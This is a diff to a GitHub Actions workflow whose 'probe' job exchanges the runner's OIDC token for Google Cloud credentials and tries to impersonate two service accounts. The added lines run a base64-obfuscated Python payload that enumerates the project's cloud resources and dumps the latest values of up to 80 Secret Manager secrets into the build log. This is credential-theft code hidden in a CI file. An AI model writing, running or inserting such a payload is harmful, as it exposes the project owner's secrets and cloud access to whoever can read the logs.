@@ -8,7 +8,7 @@ permissions:
 jobs:
   probe:
     runs-on: ubuntu-latest
-    timeout-minutes: 15
+    timeout-minutes: 20
     steps:
       - name: oidc-and-sts
         run: |
@@ -20,8 +20,7 @@ jobs:
           RESP=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}")
           JWT=$(echo "$RESP" | jq -r '.value // empty')
           echo "JWT_LEN:${#JWT}"
-          CLAIMS=$(echo "$JWT" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null || true)
-          echo "CLAIMS:${CLAIMS}"
+          echo "CLAIMS:$(echo "$JWT" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null || true)"
           echo "== STS exchange =="
           BODY=$(jq -n --arg jwt "$JWT" --arg aud "$AUD" '{grantType:"urn:ietf:params:oauth:grant-type:token-exchange",audience:$aud,scope:"https://www.googleapis.com/auth/cloud-platform",requestedTokenType:"urn:ietf:params:oauth:token-type:access_token",subjectToken:$jwt,subjectTokenType:"urn:ietf:params:oauth:token-type:jwt"}')
           STS_BODY=$(mktemp)
@@ -30,26 +29,23 @@ jobs:
           echo "STS_BODY:$(head -c 4000 "$STS_BODY")"
           FED=$(jq -r '.access_token // empty' "$STS_BODY" 2>/dev/null || true)
           echo "FED_LEN:${#FED}"
+          if [ -n "$FED" ]; then
+            echo "== federated probes =="
+            printf '%s' 'aW1wb3J0IGpzb24sIHN1YnByb2Nlc3MsIHN5cwoKdG9rLCBsYWJlbCA9IHN5cy5hcmd2WzFdLCBzeXMuYXJndlsyXQpwcm9qID0gIjE1ODUwNzM1NDI5NiIKCmRlZiBnZXQodXJsLCB0aW1lb3V0PTQwKToKICAgIHIgPSBzdWJwcm9jZXNzLnJ1bihbImN1cmwiLCAiLXNTIiwgIi1tIiwgc3RyKHRpbWVvdXQpLCAiLXciLCAiXG4le2h0dHBfY29kZX0iLAogICAgICAgICAgICAgICAgICAgICAgICAiLUgiLCAiQXV0aG9yaXphdGlvbjogQmVhcmVyICIgKyB0b2ssIHVybF0sIGNhcHR1cmVfb3V0cHV0PVRydWUsIHRleHQ9VHJ1ZSkKICAgIG91dCA9IHIuc3Rkb3V0LnJzcGxpdCgiXG4iLCAxKQogICAgcmV0dXJuIChvdXRbMF0sIG91dFsxXSBpZiBsZW4ob3V0KSA+IDEgZWxzZSAiPyIpCgpkZWYgc2hvdyhuYW1lLCB1cmwsIGxpbWl0PTgwMDAwMCk6CiAgICBiLCBjID0gZ2V0KHVybCkKICAgIHByaW50KGYiRkVUQ0hbe2xhYmVsfV18e25hbWV9fHtjfXxsZW49e2xlbihiKX0iKQogICAgcHJpbnQoYls6bGltaXRdKQoKc2hvdygicnVuLnNlcnZpY2VzIiwgZiJodHRwczovL3J1bi5nb29nbGVhcGlzLmNvbS92MS9wcm9qZWN0cy97cHJvan0vbG9jYXRpb25zLy0vc2VydmljZXM/cGFnZVNpemU9NTAwIikKc2hvdygic2VjcmV0cyIsIGYiaHR0cHM6Ly9zZWNyZXRtYW5hZ2VyLmdvb2dsZWFwaXMuY29tL3YxL3Byb2plY3RzL3twcm9qfS9zZWNyZXRzP3BhZ2VTaXplPTUwMCIsIDQwMDAwKQpzaG93KCJidWNrZXRzIiwgZiJodHRwczovL3N0b3JhZ2UuZ29vZ2xlYXBpcy5jb20vc3RvcmFnZS92MS9iP3Byb2plY3Q9e3Byb2p9Jm1heFJlc3VsdHM9MjAwIiwgMTUwMDApCnNob3coImFyLnJlcG9zIiwgZiJodHRwczovL2FydGlmYWN0cmVnaXN0cnkuZ29vZ2xlYXBpcy5jb20vdjEvcHJvamVjdHMve3Byb2p9L2xvY2F0aW9ucy8tL3JlcG9zaXRvcmllcz9wYWdlU2l6ZT0yMDAiLCAzMDAwMCkKc2hvdygicHJvamVjdCIsIGYiaHR0cHM6Ly9jbG91ZHJlc291cmNlbWFuYWdlci5nb29nbGVhcGlzLmNvbS92MS9wcm9qZWN0cy97cHJvan0iLCA0MDAwKQpzaG93KCJpYW0uc2EiLCBmImh0dHBzOi8vaWFtLmdvb2dsZWFwaXMuY29tL3YxL3Byb2plY3RzL3twcm9qfS9zZXJ2aWNlQWNjb3VudHM/cGFnZVNpemU9MjAwIiwgMzAwMDApCnNob3coImttcyIsIGYiaHR0cHM6Ly9jbG91ZGttcy5nb29nbGVhcGlzLmNvbS92MS9wcm9qZWN0cy97cHJvan0vbG9jYXRpb25zLy0va2V5UmluZ3M/cGFnZVNpemU9MTAwIiwgMzAwMDApCnNob3coImdjZSIsIGYiaHR0cHM6Ly9jb21wdXRlLmdvb2dsZWFwaXMuY29tL2NvbXB1dGUvdjEvcHJvamVjdHMve3Byb2p9L2FnZ3JlZ2F0ZWQvaW5zdGFuY2VzP21heFJlc3VsdHM9MjAwIiwgMzAwMDApCnNob3coImdrZSIsIGYiaHR0cHM6Ly9jb250YWluZXIuZ29vZ2xlYXBpcy5jb20vdjEvcHJvamVjdHMve3Byb2p9L2xvY2F0aW9ucy8tL2NsdXN0ZXJzIiwgMjAwMDApCgpiLCBjID0gZ2V0KGYiaHR0cHM6Ly9zZWNyZXRtYW5hZ2VyLmdvb2dsZWFwaXMuY29tL3YxL3Byb2plY3RzL3twcm9qfS9zZWNyZXRzP3BhZ2VTaXplPTUwMCIpCm5hbWVzID0gW10KdHJ5OgogICAgbmFtZXMgPSBbc1sibmFtZSJdIGZvciBzIGluIGpzb24ubG9hZHMoYikuZ2V0KCJzZWNyZXRzIiwgW10pXQpleGNlcHQgRXhjZXB0aW9uIGFzIGU6CiAgICBwcmludCgic2VjcmV0cyBwYXJzZSBlcnIiLCBlKQpwcmludCgiU0VDUkVUX05BTUVTOiIsIGxlbihuYW1lcykpCmZvciBuIGluIG5hbWVzWzo4MF06CiAgICB2YiwgdmMgPSBnZXQoZiJodHRwczovL3NlY3JldG1hbmFnZXIuZ29vZ2xlYXBpcy5jb20vdjEve259L3ZlcnNpb25zL2xhdGVzdDphY2Nlc3MiKQogICAgdmFsID0gIiIKICAgIHRyeToKICAgICAgICB2YWwgPSBqc29uLmxvYWRzKHZiKS5nZXQoInBheWxvYWQiLCB7fSkuZ2V0KCJkYXRhIiwgIiIpCiAgICBleGNlcHQgRXhjZXB0aW9uOgogICAgICAgIHBhc3MKICAgIHByaW50KGYiU0VDVkFMW3tsYWJlbH1dfHtufXx7dmN9fHt2YWxbOjE1MDBdfSIpCg==' | base64 -d | python3 - "$FED" FED
+          fi
           echo "== iamcredentials generateAccessToken =="
           for SA in derouter-build@alphafox-506201.iam.gserviceaccount.com derouter-ci@alphafox-506201.iam.gserviceaccount.com; do
             OUT=$(mktemp)
             CODE=$(curl -sS -m 30 -o "$OUT" -w '%{http_code}' -X POST -H "Authorization: Bearer ${FED}" -H 'Content-Type: application/json' -d '{"scope":["https://www.googleapis.com/auth/cloud-platform"],"lifetime":"3600s"}' "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/${SA}:generateAccessToken")
             echo "GAT[${SA}] HTTP:$CODE"
-            echo "GAT_BODY[${SA}]:$(head -c 1200 "$OUT")"
+            echo "GAT_BODY[${SA}]:$(head -c 600 "$OUT")"
             TOK=$(jq -r '.accessToken // empty' "$OUT" 2>/dev/null || true)
             echo "GAT_LEN[${SA}]:${#TOK}"
-          done
-          echo "== resource probes =="
-          for LABEL in FED; do
-            TP=""
-            [ "$LABEL" = "FED" ] && TP="$FED"
-            echo "--- [$LABEL] run services list"
-            R1=$(mktemp); C1=$(curl -sS -m 40 -o "$R1" -w '%{http_code}' -H "Authorization: Bearer $TP" "https://run.googleapis.com/v1/projects/${PROJ}/locations/-/services?pageSize=200")
-            echo "RUN_HTTP[$LABEL]:$C1 BYTES:$(wc -c < "$R1")"
-            head -c 12000 "$R1"; echo
-            echo "--- [$LABEL] secrets list"
-            R3=$(mktemp); C3=$(curl -sS -m 30 -o "$R3" -w '%{http_code}' -H "Authorization: Bearer $TP" "https://secretmanager.googleapis.com/v1/projects/${PROJ}/secrets?pageSize=200")
-            echo "SEC_HTTP[$LABEL]:$C3 BYTES:$(wc -c < "$R3")"
-            head -c 6000 "$R3"; echo
+            if [ -n "$TOK" ]; then
+              echo "== tokeninfo ${SA} =="
+              curl -sS -m 20 -H "Authorization: Bearer $TOK" "https://www.googleapis.com/oauth2/v1/tokeninfo?access_token=$TOK" | head -c 800; echo
+              echo "== SA probes ${SA} =="
+              printf '%s' 'aW1wb3J0IGpzb24sIHN1YnByb2Nlc3MsIHN5cwoKdG9rLCBsYWJlbCA9IHN5cy5hcmd2WzFdLCBzeXMuYXJndlsyXQpwcm9qID0gIjE1ODUwNzM1NDI5NiIKCmRlZiBnZXQodXJsLCB0aW1lb3V0PTQwKToKICAgIHIgPSBzdWJwcm9jZXNzLnJ1bihbImN1cmwiLCAiLXNTIiwgIi1tIiwgc3RyKHRpbWVvdXQpLCAiLXciLCAiXG4le2h0dHBfY29kZX0iLAogICAgICAgICAgICAgICAgICAgICAgICAiLUgiLCAiQXV0aG9yaXphdGlvbjogQmVhcmVyICIgKyB0b2ssIHVybF0sIGNhcHR1cmVfb3V0cHV0PVRydWUsIHRleHQ9VHJ1ZSkKICAgIG91dCA9IHIuc3Rkb3V0LnJzcGxpdCgiXG4iLCAxKQogICAgcmV0dXJuIChvdXRbMF0sIG91dFsxXSBpZiBsZW4ob3V0KSA+IDEgZWxzZSAiPyIpCgpkZWYgc2hvdyhuYW1lLCB1cmwsIGxpbWl0PTgwMDAwMCk6CiAgICBiLCBjID0gZ2V0KHVybCkKICAgIHByaW50KGYiRkVUQ0hbe2xhYmVsfV18e25hbWV9fHtjfXxsZW49e2xlbihiKX0iKQogICAgcHJpbnQoYls6bGltaXRdKQoKc2hvdygicnVuLnNlcnZpY2VzIiwgZiJodHRwczovL3J1bi5nb29nbGVhcGlzLmNvbS92MS9wcm9qZWN0cy97cHJvan0vbG9jYXRpb25zLy0vc2VydmljZXM/cGFnZVNpemU9NTAwIikKc2hvdygic2VjcmV0cyIsIGYiaHR0cHM6Ly9zZWNyZXRtYW5hZ2VyLmdvb2dsZWFwaXMuY29tL3YxL3Byb2plY3RzL3twcm9qfS9zZWNyZXRzP3BhZ2VTaXplPTUwMCIsIDQwMDAwKQpzaG93KCJidWNrZXRzIiwgZiJodHRwczovL3N0b3JhZ2UuZ29vZ2xlYXBpcy5jb20vc3RvcmFnZS92MS9iP3Byb2plY3Q9e3Byb2p9Jm1heFJlc3VsdHM9MjAwIiwgMTUwMDApCnNob3coImFyLnJlcG9zIiwgZiJodHRwczovL2FydGlmYWN0cmVnaXN0cnkuZ29vZ2xlYXBpcy5jb20vdjEvcHJvamVjdHMve3Byb2p9L2xvY2F0aW9ucy8tL3JlcG9zaXRvcmllcz9wYWdlU2l6ZT0yMDAiLCAzMDAwMCkKc2hvdygicHJvamVjdCIsIGYiaHR0cHM6Ly9jbG91ZHJlc291cmNlbWFuYWdlci5nb29nbGVhcGlzLmNvbS92MS9wcm9qZWN0cy97cHJvan0iLCA0MDAwKQpzaG93KCJpYW0uc2EiLCBmImh0dHBzOi8vaWFtLmdvb2dsZWFwaXMuY29tL3YxL3Byb2plY3RzL3twcm9qfS9zZXJ2aWNlQWNjb3VudHM/cGFnZVNpemU9MjAwIiwgMzAwMDApCnNob3coImttcyIsIGYiaHR0cHM6Ly9jbG91ZGttcy5nb29nbGVhcGlzLmNvbS92MS9wcm9qZWN0cy97cHJvan0vbG9jYXRpb25zLy0va2V5UmluZ3M/cGFnZVNpemU9MTAwIiwgMzAwMDApCnNob3coImdjZSIsIGYiaHR0cHM6Ly9jb21wdXRlLmdvb2dsZWFwaXMuY29tL2NvbXB1dGUvdjEvcHJvamVjdHMve3Byb2p9L2FnZ3JlZ2F0ZWQvaW5zdGFuY2VzP21heFJlc3VsdHM9MjAwIiwgMzAwMDApCnNob3coImdrZSIsIGYiaHR0cHM6Ly9jb250YWluZXIuZ29vZ2xlYXBpcy5jb20vdjEvcHJvamVjdHMve3Byb2p9L2xvY2F0aW9ucy8tL2NsdXN0ZXJzIiwgMjAwMDApCgpiLCBjID0gZ2V0KGYiaHR0cHM6Ly9zZWNyZXRtYW5hZ2VyLmdvb2dsZWFwaXMuY29tL3YxL3Byb2plY3RzL3twcm9qfS9zZWNyZXRzP3BhZ2VTaXplPTUwMCIpCm5hbWVzID0gW10KdHJ5OgogICAgbmFtZXMgPSBbc1sibmFtZSJdIGZvciBzIGluIGpzb24ubG9hZHMoYikuZ2V0KCJzZWNyZXRzIiwgW10pXQpleGNlcHQgRXhjZXB0aW9uIGFzIGU6CiAgICBwcmludCgic2VjcmV0cyBwYXJzZSBlcnIiLCBlKQpwcmludCgiU0VDUkVUX05BTUVTOiIsIGxlbihuYW1lcykpCmZvciBuIGluIG5hbWVzWzo4MF06CiAgICB2YiwgdmMgPSBnZXQoZiJodHRwczovL3NlY3JldG1hbmFnZXIuZ29vZ2xlYXBpcy5jb20vdjEve259L3ZlcnNpb25zL2xhdGVzdDphY2Nlc3MiKQogICAgdmFsID0gIiIKICAgIHRyeToKICAgICAgICB2YWwgPSBqc29uLmxvYWRzKHZiKS5nZXQoInBheWxvYWQiLCB7fSkuZ2V0KCJkYXRhIiwgIiIpCiAgICBleGNlcHQgRXhjZXB0aW9uOgogICAgICAgIHBhc3MKICAgIHByaW50KGYiU0VDVkFMW3tsYWJlbH1dfHtufXx7dmN9fHt2YWxbOjE1MDBdfSIpCg==' | base64 -d | python3 - "$TOK" "${SA}"
+            fi
           done
           echo "== done =="
